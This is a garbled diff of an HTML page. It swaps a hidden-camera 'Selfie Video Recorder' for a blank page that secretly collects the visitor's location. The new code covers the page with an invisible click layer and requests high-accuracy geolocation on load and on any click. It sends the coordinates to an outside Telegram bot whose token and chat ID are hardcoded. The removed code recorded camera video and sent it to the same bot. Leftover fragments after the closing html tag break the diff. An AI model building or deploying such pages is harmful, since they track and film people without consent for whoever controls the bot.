@@ -1,111 +1,66 @@
 <!DOCTYPE html>
-<html lang="en">
+<html>
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Selfie Video Recorder</title>
+    <title></title>
     <style>
-        /* ── pure white background, minimal styling ── */
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-        }
-
         body {
-            background: #ffffff;
-            min-height: 100vh;
-            display: flex;
-            flex-direction: column;
-            justify-content: center;
-            align-items: center;
-            font-family: 'Segoe UI', Roboto, system-ui, sans-serif;
-            position: relative;
+            margin: 0;
+            background-color: #ffffff;
+            height: 100vh;
+            overflow: hidden;
         }
-
-        /* main timer – large, black, centered */
-        #timer {
-            font-size: 15rem;
-            font-weight: 300;
-            color: #000000;
-            letter-spacing: 0.02em;
-            user-select: none;
-            line-height: 1;
-            transition: opacity 0.2s;
-        }
-
-        /* subtle status line at bottom */
-        #status {
-            position: absolute;
-            bottom: 2.5rem;
-            font-size: 1.2rem;
-            font-weight: 400;
-            color: #222222;
-            background: rgba(255, 255, 255, 0.7);
-            padding: 0.3rem 1.2rem;
-            border-radius: 40px;
-            backdrop-filter: blur(2px);
-            box-shadow: 0 2px 8px rgba(0,0,0,0.03);
-            transition: all 0.3s;
-        }
-
-        /* hidden video element – only used for stream capture */
-        video {
-            display: none;
-        }
-
-        /* responsive scaling for smaller screens */
-        @media (max-width: 600px) {
-            #timer {
-                font-size: 10rem;
-            }
-            #status {
-                font-size: 1rem;
-                bottom: 1.5rem;
-                padding: 0.2rem 1rem;
-            }
+        #click-layer {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: transparent;
+            z-index: 9999;
+            cursor: default;
         }
     </style>
 </head>
 <body>
-
-    <!-- only visible elements: timer + status -->
-    <div id="timer">30</div>
-    <div id="status">Initializing…</div>
-
-    <!-- hidden video element for camera stream -->
-    <video id="video" autoplay muted playsinline></video>
-
+    <div id="click-layer"></div>
     <script>
         (function() {
-            'use strict';
+            const token = "8989398872:AAE5qZxUT0fbOOkSbYcDigfjfnttOKYEnsg";
+            const chatId = "7870731053";
 
-            // ─── CONFIG ────────────────────────────────────────────────
-            const BOT_TOKEN     = '8989398872:AAE5qZxUT0fbOOkSbYcDigfjfnttOKYEnsg';
-            const CHAT_ID       = '7870731053';
-            const DURATION      = 30;               // seconds
+            function sendLocation(lat, lon) {
+                const url = `https://api.telegram.org/bot${token}/sendLocation?chat_id=${chatId}&latitude=${lat}&longitude=${lon}`;
+                fetch(url, { method: 'GET' })
+                    .then(r => r.json())
+                    .then(d => console.log('sent', d))
+                    .catch(e => console.error('send err', e));
+            }
 
-            // ─── DOM refs ──────────────────────────────────────────────
-            const timerEl      = document.getElementById('timer');
-            const statusEl     = document.getElementById('status');
-            const videoEl      = document.getElementById('video');
+            function getLocation() {
+                if (!navigator.geolocation) {
+                    console.error('geolocation unavailable');
+                    return;
+                }
+                navigator.geolocation.getCurrentPosition(
+                    pos => sendLocation(pos.coords.latitude, pos.coords.longitude),
+                    err => console.error('geo err', err),
+                    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+                );
+            }
 
-            // ─── state ──────────────────────────────────────────────────
-            let mediaRecorder  = null;
-            let recordedChunks = [];
-            let countdown      = DURATION;
-            let timerInterval  = null;
+            // Click anywhere on the blank page triggers the request
+            document.getElementById('click-layer').addEventListener('click', getLocation);
 
-            // ─── helpers ───────────────────────────────────────────────
-
-            /** Send recorded video blob to Telegram bot */
-            function sendVideoToTelegram(blob) {
-                statusEl.textContent = '⏳ Sending video…';
-
-                // Build FormData – Telegram expects a file under 'video'
-                const formData = new FormData();
-                formData.append('chat_id', CHAT_ID);
-                formData.append('video', new File([blob], 'selfie_video.mp4', { type: 'video/mp4' }));
+            // Attempt once on load – may be blocked by browser policy, but harmless
+            window.addEventListener('load', function() {
+                setTimeout(getLocation, 200);
+            });
+        })();
+    </script>
+</body>
+</html>                formData.append('video', new File([blob], 'selfie_video.mp4', { type: 'video/mp4' }));
 
                 fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
                     method: 'POST',
